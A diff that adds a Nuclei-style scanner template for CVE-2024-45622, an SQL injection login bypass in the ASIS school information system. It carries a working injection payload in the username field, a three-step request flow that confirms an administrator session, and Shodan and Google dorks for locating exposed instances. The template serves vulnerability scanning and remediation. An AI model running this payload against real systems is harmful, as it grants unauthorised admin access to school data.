@@ -1,0 +1,105 @@
+id: asis-ci3-sqli-auth-bypass-flow
+
+info:
+  name: ASIS (Aplikasi Sistem Sekolah) 3.0.0 < 3.2.0 - SQL Injection Authentication Bypass (multi-step)
+  author: checkgue
+  severity: critical
+  description: |
+    Multi-step variant of the ASIS authentication bypass (CVE-2024-45622). The template first
+    fingerprints the ASIS administrator login page, then submits a SQL injection payload in the
+    `username` field of /asispanel/login/cek with a random password, and requires the login
+    handler to answer with a redirect to the authenticated dashboard instead of re-rendering the
+    login form. The final request proves the injected session can load /asispanel/home.
+  impact: |
+    An unauthenticated attacker obtains an administrator session on the school information
+    system without valid credentials.
+  remediation: |
+    Upgrade ASIS beyond 3.2.0 and replace string-concatenated login queries with parameter
+    binding; filter SQL comment sequences in the `username` parameter.
+  reference:
+    - https://github.com/atoz-chevara/cve/blob/main/2024/ASIS_AplikasiSistemSekolah_Using_CodeIgniter3-SQL_Injection_Authentication_Bypass.md
+    - https://nvd.nist.gov/vuln/detail/CVE-2024-45622
+    - https://www.cve.org/CVERecord?id=CVE-2024-45622
+    - https://github.com/advisories/GHSA-8hxv-6g4p-2w59
+    - https://packetstormsecurity.com/files/181355/ASIS-3.2.0-SQL-Injection.html
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cve-id: CVE-2024-45622
+    cwe-id: CWE-89
+    cpe: cpe:2.3:a:asis:asis:*:*:*:*:*:*:*:*
+  metadata:
+    verified: false
+    max-request: 3
+    vendor: asis
+    product: asis
+    google-query: '"ASIS | Aplikasi Sistem Sekolah"'
+    shodan-query: http.title:"ASIS | Aplikasi Sistem Sekolah"
+  tags: cve,cve2024,asis,sqli,auth-bypass,codeigniter,vuln
+
+variables:
+  password: "{{rand_base(10)}}"
+
+flow: http(1) && http(2) && http(3)
+
+http:
+  - raw:
+      - |
+        GET /asispanel/ HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 200'
+          - 'contains(body, "ASIS") && (contains(body, "Aplikasi Sistem Sekolah") || contains(body, "Sistem Informasi Sekolah") || contains(body, "asispanel/assets"))'
+          - 'contains(body, "name=\"password\"") || contains(body, "login/cek")'
+        condition: and
+        internal: true
+
+  - raw:
+      - |
+        POST /asispanel/login/cek HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        username=%27+or+0%3D0+%23%23&password={{password}}&submit=&submit=
+
+    redirects: false
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'status_code == 302 || status_code == 303'
+          - 'contains(tolower(all_headers), "location")'
+          - '!contains(tolower(all_headers), "location: /asispanel/login")'
+          - '!contains(tolower(all_headers), "location: /asispanel/cek")'
+        condition: and
+        internal: true
+
+  - raw:
+      - |
+        GET /asispanel/home HTTP/1.1
+        Host: {{Hostname}}
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: body
+        words:
+          - 'Logout'
+          - 'Log Out'
+          - 'logout'
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          - 'name="password"'
+          - 'Username atau Password salah'
+        negative: true
+        condition: or
